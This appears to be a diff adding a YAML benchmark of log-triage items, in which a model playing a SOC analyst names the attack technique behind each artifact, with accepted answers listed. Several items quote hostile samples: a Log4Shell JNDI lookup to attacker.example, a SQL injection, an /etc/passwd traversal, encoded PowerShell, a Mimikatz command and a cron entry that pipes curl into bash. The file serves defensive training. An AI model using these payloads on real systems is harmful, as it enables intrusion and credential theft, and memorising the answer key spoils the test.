@@ -1,0 +1,83 @@
+name: Log & Indicator Triage
+description: Identify the attack technique from raw log lines and command artifacts.
+system_prompt: |
+  You are a SOC analyst triaging logs. Given the artifact, name the attack
+  technique or vulnerability class in standard terminology. Be concise.
+
+tests:
+  - name: log4shell-jndi
+    prompt: |
+      User-Agent header in nginx access log:
+        ${jndi:ldap://attacker.example/a}
+    answers: ["Log4Shell", "JNDI injection", "CVE-2021-44228", "Log4j RCE"]
+
+  - name: union-select
+    prompt: |
+      Web server query string:
+        ?id=1' UNION SELECT username,password FROM users--
+    answers: ["SQL injection", "SQLi", "UNION-based SQL injection"]
+
+  - name: traversal-etcpasswd
+    prompt: |
+      Web request:
+        GET /static?file=../../../../etc/passwd
+    answers: ["path traversal", "directory traversal", "LFI"]
+
+  - name: powershell-encoded
+    prompt: |
+      Sysmon event:
+        powershell.exe -nop -w hidden -enc JABjAGwAaQBlAG4AdAA9AE4AZQB3AC0ATwBiAGoAZQBjAHQA...
+    answers: ["encoded PowerShell", "obfuscated PowerShell", "base64 PowerShell", "PowerShell EncodedCommand", "PowerShell obfuscation"]
+
+  - name: mimikatz-sekurlsa
+    prompt: |
+      Process command-line:
+        cmd.exe /c "mimikatz.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" exit"
+    answers: ["credential dumping", "LSASS dumping", "Mimikatz", "credential access"]
+
+  - name: bloodhound-sharphound
+    prompt: |
+      Suspicious binary on a domain-joined host named `SharpHound.exe` runs
+      and produces a `.zip` containing JSON files of users, computers, groups,
+      and ACLs.
+    answers: ["BloodHound", "AD reconnaissance", "Active Directory enumeration", "domain enumeration", "discovery"]
+
+  - name: web-shell-cmd
+    prompt: |
+      Apache access log:
+        POST /uploads/img.php?cmd=whoami HTTP/1.1
+    answers: ["web shell", "webshell", "RCE via web shell"]
+
+  - name: suspicious-cron
+    prompt: |
+      New entry in /etc/cron.d/.update:
+        */1 * * * * root curl -fsSL http://1.2.3.4/x.sh | bash
+    answers: ["persistence", "cron persistence", "scheduled task persistence", "malicious cron"]
+
+  - name: dns-exfil-long-subdomain
+    prompt: |
+      Repeated DNS queries:
+        a3f9b....{200 chars of base32}....q.exfil.attacker.tld TXT
+    answers: ["DNS exfiltration", "DNS tunneling", "DNS C2"]
+
+  - name: smb-anonymous-share
+    prompt: |
+      Outbound connections from a workstation to TCP/445 of unknown internal
+      hosts, sequentially across the /24, in under 30 seconds.
+    answers: ["SMB scanning", "lateral movement", "network discovery", "host enumeration"]
+
+  - name: ssh-bruteforce
+    prompt: |
+      Auth log:
+        Failed password for invalid user admin from 203.0.113.7 port 51234 ssh2
+        Failed password for invalid user root from 203.0.113.7 port 51244 ssh2
+        Failed password for invalid user postgres from 203.0.113.7 port 51260 ssh2
+        ... 1500 lines in 2 minutes ...
+    answers: ["SSH brute force", "brute force", "password spray", "credential stuffing"]
+
+  - name: ntlm-relay-coerce
+    prompt: |
+      DC event log shows authentication attempts from `\\<attacker-ip>\pipe\` and
+      shortly afterwards an attacker host appears to authenticate as a domain
+      controller machine account against LDAP.
+    answers: ["NTLM relay", "PetitPotam", "coerced authentication", "SMB relay"]
